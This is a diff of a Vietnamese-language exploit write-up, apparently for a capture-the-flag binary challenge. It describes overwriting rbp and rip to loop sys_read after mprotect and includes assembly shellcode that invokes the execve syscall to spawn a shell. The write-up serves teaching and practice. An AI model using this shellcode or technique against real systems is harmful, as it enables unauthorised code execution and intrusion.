@@ -26,21 +26,18 @@ mprotect(0x400000,0x100,7) -->  0x0000000000400000 0x0000000000401000 0x00000000
 đồng thời overwrite rbp -> 0x400b00 , rip -> 0x40010b để chạy lại sys_read
 
 #### Bước 2: 
-Lặp laị và ghi đè lên rw_section
+Loop để read vào địa chỉ 0x400a00
 
 <img width="508" height="116" alt="image" src="https://github.com/user-attachments/assets/0aa647b9-6c7f-40ef-bd29-d37e000326c1" />
 
 Hiện tại rbp đang = 0x400b00 nên ta sẽ nhập shellcode vao địa chỉ 0x400a00
-
-asm
-'''
 
     mov rdi,0x0000000000400a40
     mov rax, 0x3b
     xor rdx,rdx
     xor rsi,rsi
     syscall
-'''
+
 
 <img width="644" height="280" alt="image" src="https://github.com/user-attachments/assets/99dd22c7-2ccf-4d14-ab66-26c6d9d0bd64" />
 
